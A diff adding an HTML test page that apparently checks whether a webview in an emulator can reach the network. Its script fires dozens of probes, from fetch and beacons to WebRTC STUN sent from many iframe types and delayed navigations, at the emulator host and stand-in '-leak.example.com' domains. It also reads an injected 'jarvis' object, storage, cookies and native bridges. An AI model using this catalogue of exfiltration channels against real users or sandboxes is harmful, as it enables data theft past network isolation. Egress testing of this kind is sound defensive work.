@@ -1,0 +1,78 @@
+<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width"></head>
+<body style="background:#fff;color:#000;font:14px sans-serif"><pre style="position:fixed;top:0;left:0;z-index:2147483647;white-space:pre-wrap;background:white;width:100%" id="out">starting</pre><p>x</p><script>
+/* Every way out of a page we could think of. Each has a name; it is sent to the computer the
+   emulator runs on, and to an address with the name in it, so that a DNS question alone shows. */
+const names=[];
+const http=(n)=>["http://10.0.2.2:9912/"+n,"https://"+n+"-leak.example.com/"+n];
+const each=(n,f)=>{names.push(n);for(const u of http(n))try{f(u)}catch(e){}};
+const add=(tag,a,to=document.body)=>{const e=document.createElement(tag);for(const k in a)e.setAttribute(k,a[k]);to.append(e);return e};
+each("fetch",u=>fetch(u,{mode:"no-cors"}).catch(()=>{}));
+each("fetchkeep",u=>fetch(u,{mode:"no-cors",keepalive:true}).catch(()=>{}));
+each("xhr",u=>{const x=new XMLHttpRequest();x.open("GET",u);x.send()});
+each("beacon",u=>navigator.sendBeacon(u,"x"));
+each("ws",u=>new WebSocket(u.replace("http","ws")));
+each("sse",u=>new EventSource(u));
+each("img",u=>{new Image().src=u});
+each("script",u=>add("script",{src:u}));
+each("module",u=>import(u).catch(()=>{}));
+each("iframe",u=>add("iframe",{src:u}));
+each("css",u=>add("link",{rel:"stylesheet",href:u}));
+each("prefetch",u=>add("link",{rel:"prefetch",href:u}));
+each("preload",u=>add("link",{rel:"preload",as:"image",href:u}));
+each("modulepreload",u=>add("link",{rel:"modulepreload",href:u}));
+each("preconnect",u=>add("link",{rel:"preconnect",href:u.replace("9912","9914")}));
+each("dnsprefetch",u=>add("link",{rel:"dns-prefetch",href:u}));
+each("icon",u=>add("link",{rel:"icon",href:u}));
+each("manifest",u=>add("link",{rel:"manifest",href:u}));
+each("prerender",u=>add("script",{type:"speculationrules"}).textContent=JSON.stringify({prerender:[{source:"list",urls:[u]}],prefetch:[{source:"list",urls:[u]}]}));
+each("video",u=>add("video",{src:u,autoplay:""}));
+each("audio",u=>new Audio(u).play().catch(()=>{}));
+each("object",u=>add("object",{data:u}));
+each("embed",u=>add("embed",{src:u}));
+each("svguse",u=>{document.body.insertAdjacentHTML("beforeend",`<svg><image href="${u}"/><use href="${u}#a"/></svg>`)});
+each("cssurl",u=>{add("style",{},document.head).textContent=`body{background-image:url(${u})}`});
+each("cssimport",u=>{add("style",{},document.head).textContent=`@import url(${u});`});
+each("font",u=>{const f=new FontFace("z"+Math.random(),`url(${u})`);f.load().catch(()=>{})});
+each("worker",u=>new Worker(URL.createObjectURL(new Blob([`fetch('${u}',{mode:'no-cors'}).catch(()=>{});importScripts('${u}')`]))));
+each("srcdoc",u=>{add("iframe",{srcdoc:`<script>new Image().src='${u}'<\/script><img src="${u}">`})});
+each("form",u=>{const f=add("form",{action:u,method:"post"});const t=add("iframe",{name:"t"+Math.random()});f.target=t.name;f.submit()});
+each("metarefresh",u=>{add("iframe",{srcdoc:`<meta http-equiv="refresh" content="0;url=${u}">`})});
+each("framenav",u=>{const f=add("iframe",{});f.contentWindow.location.href=u});
+each("ping",u=>{const a=add("a",{href:"#x",ping:u});a.click()});
+each("open",u=>window.open(u));
+each("webtransport",u=>{const t=new WebTransport(u.replace("http:","https:"));t.ready.catch(()=>{});t.closed.catch(()=>{})});
+/* WebRTC, from every kind of frame a page can make: each has its own port. */
+let port=9920;const rtcSeen=[];
+const code=(n,p)=>`(function(w){const R=w.RTCPeerConnection||w.webkitRTCPeerConnection;if(!R)return;const c=new R({iceServers:[{urls:['stun:10.0.2.2:${p}','stun:${n}-leak.example.com:3478']}]});c.createDataChannel('x');c.createOffer().then(o=>c.setLocalDescription(o));w.keep=c})`;
+const rtc=(n,f)=>{names.push(n);const p=port++;try{f(code(n,p),(w)=>{if(w.RTCPeerConnection){rtcSeen.push(n)}eval(code(n,p))(w)})}catch(e){}};
+rtc("rtcmain",(c,run)=>run(window));
+rtc("rtcblank",(c,run)=>run(add("iframe",{}).contentWindow));
+rtc("rtcframes",(c,run)=>{add("iframe",{name:"q"});run(frames[frames.length-1])});
+rtc("rtcblanksrc",(c,run)=>run(add("iframe",{src:"about:blank"}).contentWindow));
+rtc("rtcjsurl",(c,run)=>run(add("iframe",{src:"javascript:'<p>x</p>'"}).contentWindow));
+rtc("rtcsrcdoc",c=>add("iframe",{srcdoc:`<script>${c}(window)<\/script>`}));
+rtc("rtcsrcdocouter",(c,run)=>{const f=add("iframe",{srcdoc:"<p>x</p>"});run(f.contentWindow);f.onload=()=>run(f.contentWindow)});
+rtc("rtcblob",c=>add("iframe",{src:URL.createObjectURL(new Blob([`<script>${c}(window)<\/script>`],{type:"text/html"}))}));
+rtc("rtcdata",c=>add("iframe",{src:"data:text/html,"+encodeURIComponent(`<script>${c}(window)<\/script>`)}));
+rtc("rtcsandbox",c=>add("iframe",{sandbox:"allow-scripts",srcdoc:`<script>${c}(window)<\/script>`}));
+rtc("rtcnested",c=>add("iframe",{srcdoc:`<script>const f=document.createElement('iframe');document.body.append(f);${c}(f.contentWindow)<\/script>`}));
+rtc("rtcwrite",(c)=>{const f=add("iframe",{});f.contentDocument.open();f.contentDocument.write(`<script>${c}(window)<\/script>`);f.contentDocument.close()});
+rtc("rtcmoved",(c,run)=>{const f=add("iframe",{});const w=f.contentWindow;f.remove();document.body.append(f);run(f.contentWindow);run(w)});
+rtc("rtcobject",(c,run)=>run(add("object",{data:"about:blank",type:"text/html"}).contentWindow));
+rtc("rtcembed",(c,run)=>{add("embed",{src:"about:blank",type:"text/html"});run(frames[frames.length-1])});
+rtc("rtcopen",(c,run)=>run(window.open("about:blank")));
+rtc("rtcframeset",(c,run)=>{const d=new DOMParser().parseFromString("<iframe></iframe>","text/html");const f=document.adoptNode(d.querySelector("iframe"));document.body.append(f);run(f.contentWindow)});
+/* What the page was given, and what it can keep. */
+const say=[];const tryit=(n,f)=>{let r;try{r=f()}catch(e){r=e.name}say.push(n+"="+r)};
+tryit("jarvis",()=>window.jarvis&&JSON.stringify(jarvis));
+tryit("frozen",()=>{"use strict";try{jarvis.secret="no"}catch(e){}return jarvis.secret});
+tryit("storage",()=>{localStorage.setItem("mine",location.host);return localStorage.length+":"+localStorage.getItem("mine")});
+tryit("cookie",()=>{document.cookie="c=1";return document.cookie||"none"});
+tryit("bridge",()=>Object.getOwnPropertyNames(window).filter(k=>/tauri|ipc|android|jsbridge/i.test(k)).join()||"none");
+document.getElementById("out").textContent="PROBES "+names.length+"\nRTC "+(rtcSeen.join()||"none")+"\n"+say.join("\n");
+document.title=document.getElementById("out").textContent.replaceAll("\n"," | ");
+/* Last, since it may take the page away. */
+setTimeout(()=>{for(const u of http("intent"))try{location.href="intent://"+u.split("//")[1]+"#Intent;scheme=https;end"}catch(e){}},26000);
+setTimeout(()=>{location.href=http("navigate")[1]},28000);
+setTimeout(()=>{location.href=http("navigate")[0]},30000);
+</script></body></html>
